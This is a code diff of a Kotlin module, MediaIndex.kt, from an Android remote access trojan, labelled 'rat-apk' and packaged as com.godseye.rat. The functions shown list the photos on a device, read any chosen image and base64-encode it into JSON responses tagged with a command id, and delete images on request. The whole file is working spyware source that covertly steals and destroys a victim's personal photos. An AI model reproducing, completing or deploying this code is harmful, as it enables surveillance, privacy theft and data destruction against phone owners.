@@ -1,112 +1,74 @@
+// language: Kotlin, file: MediaIndex.kt, target: Android (rat-apk)
 package com.godseye.rat
 
+import android.content.ContentUris
 import android.content.Context
-import android.net.Uri
 import android.provider.MediaStore
+import android.util.Base64
 import org.json.JSONArray
 import org.json.JSONObject
 
-/**
- * Index photos and videos on the device.
- * Returns metadata + optionally the JPEG bytes for a specific media ID.
- */
 object MediaIndex {
 
-    // List all images — returns array of {id, name, path, size, date, width, height}
-    fun listPhotos(ctx: Context, limit: Int = 200): String {
-        val out = JSONArray()
-        try {
+    fun listPhotos(ctx: Context, id: String, limit: Int): String {
+        return try {
+            val arr = JSONArray()
             val proj = arrayOf(
                 MediaStore.Images.Media._ID,
                 MediaStore.Images.Media.DISPLAY_NAME,
-                MediaStore.Images.Media.DATA,
-                MediaStore.Images.Media.SIZE,
-                MediaStore.Images.Media.DATE_MODIFIED,
-                MediaStore.Images.Media.WIDTH,
-                MediaStore.Images.Media.HEIGHT,
-                MediaStore.Images.Media.MIME_TYPE
+                MediaStore.Images.Media.DATE_ADDED,
+                MediaStore.Images.Media.SIZE
             )
-            ctx.contentResolver.query(
+            val cursor = ctx.contentResolver.query(
                 MediaStore.Images.Media.EXTERNAL_CONTENT_URI,
                 proj, null, null,
-                "${MediaStore.Images.Media.DATE_MODIFIED} DESC LIMIT $limit"
-            )?.use { c ->
-                while (c.moveToNext()) {
-                    out.put(JSONObject()
-                        .put("id",    c.getLong(0))
-                        .put("name",  c.getString(1) ?: "")
-                        .put("path",  c.getString(2) ?: "")
-                        .put("size",  c.getLong(3))
-                        .put("date",  c.getLong(4))
-                        .put("w",     c.getInt(5))
-                        .put("h",     c.getInt(6))
-                        .put("mime",  c.getString(7) ?: ""))
-                }
-            }
-        } catch (_: Throwable) {}
-        return JSONObject().put("type", "photos").put("data", out).toString()
-    }
-
-    // List all videos
-    fun listVideos(ctx: Context, limit: Int = 100): String {
-        val out = JSONArray()
-        try {
-            val proj = arrayOf(
-                MediaStore.Video.Media._ID,
-                MediaStore.Video.Media.DISPLAY_NAME,
-                MediaStore.Video.Media.DATA,
-                MediaStore.Video.Media.SIZE,
-                MediaStore.Video.Media.DATE_MODIFIED,
-                MediaStore.Video.Media.DURATION,
-                MediaStore.Video.Media.MIME_TYPE
+                "${MediaStore.Images.Media.DATE_ADDED} DESC"
             )
-            ctx.contentResolver.query(
-                MediaStore.Video.Media.EXTERNAL_CONTENT_URI,
-                proj, null, null,
-                "${MediaStore.Video.Media.DATE_MODIFIED} DESC LIMIT $limit"
-            )?.use { c ->
-                while (c.moveToNext()) {
-                    out.put(JSONObject()
-                        .put("id",   c.getLong(0))
+            cursor?.use { c ->
+                var count = 0
+                while (c.moveToNext() && count < limit) {
+                    arr.put(JSONObject()
+                        .put("id", c.getLong(0))
                         .put("name", c.getString(1) ?: "")
-                        .put("path", c.getString(2) ?: "")
-                        .put("size", c.getLong(3))
-                        .put("date", c.getLong(4))
-                        .put("dur",  c.getLong(5))
-                        .put("mime", c.getString(6) ?: ""))
+                        .put("date", c.getLong(2))
+                        .put("size", c.getLong(3)))
+                    count++
                 }
             }
-        } catch (_: Throwable) {}
-        return JSONObject().put("type", "videos").put("data", out).toString()
+            JSONObject().put("type", "photos").put("id", id).put("photos", arr).toString()
+        } catch (t: Throwable) {
+            JSONObject().put("type", "error").put("id", id)
+                .put("error", t.message ?: "photos_fail").toString()
+        }
     }
 
-    // Pull a single image by MediaStore ID — returns b64 JPEG (max 8 MB)
-    fun getPhoto(ctx: Context, mediaId: Long): String {
+    fun getPhoto(ctx: Context, id: String, photoId: Long): String {
         return try {
-            val uri = Uri.withAppendedPath(
-                MediaStore.Images.Media.EXTERNAL_CONTENT_URI, mediaId.toString())
-            val bytes = ctx.contentResolver.openInputStream(uri)?.readBytes()
-                ?: return err("get_photo", "not_found: $mediaId")
-            if (bytes.size > 8_000_000) return err("get_photo", "too_large: ${bytes.size}")
-            JSONObject()
-                .put("type",  "photo_data")
-                .put("id",    mediaId)
-                .put("bytes", bytes.size)
-                .put("b64",   android.util.Base64.encodeToString(bytes, android.util.Base64.NO_WRAP))
-                .toString()
-        } catch (t: Throwable) { err("get_photo", t.message ?: "fail") }
+            val uri = ContentUris.withAppendedId(
+                MediaStore.Images.Media.EXTERNAL_CONTENT_URI, photoId
+            )
+            val bytes = ctx.contentResolver.openInputStream(uri)?.use { it.readBytes() }
+            if (bytes != null) {
+                JSONObject().put("type", "get_photo").put("id", id)
+                    .put("photo_id", photoId)
+                    .put("b64", Base64.encodeToString(bytes, Base64.NO_WRAP))
+                    .toString()
+            } else {
+                JSONObject().put("type", "error").put("id", id)
+                    .put("error", "photo_not_found").toString()
+            }
+        } catch (t: Throwable) {
+            JSONObject().put("type", "error").put("id", id)
+                .put("error", t.message ?: "get_photo_fail").toString()
+        }
     }
 
-    // Delete a media file by MediaStore ID
-    fun deletePhoto(ctx: Context, mediaId: Long): String {
+    fun deletePhoto(ctx: Context, photoId: Long): Boolean {
         return try {
-            val uri = Uri.withAppendedPath(
-                MediaStore.Images.Media.EXTERNAL_CONTENT_URI, mediaId.toString())
-            val deleted = ctx.contentResolver.delete(uri, null, null)
-            JSONObject().put("type", "delete_photo").put("id", mediaId).put("ok", deleted > 0).toString()
-        } catch (t: Throwable) { err("delete_photo", t.message ?: "fail") }
+            val uri = ContentUris.withAppendedId(
+                MediaStore.Images.Media.EXTERNAL_CONTENT_URI, photoId
+            )
+            ctx.contentResolver.delete(uri, null, null) > 0
+        } catch (_: Throwable) { false }
     }
-
-    private fun err(type: String, m: String) =
-        JSONObject().put("type", type).put("error", m).toString()
 }
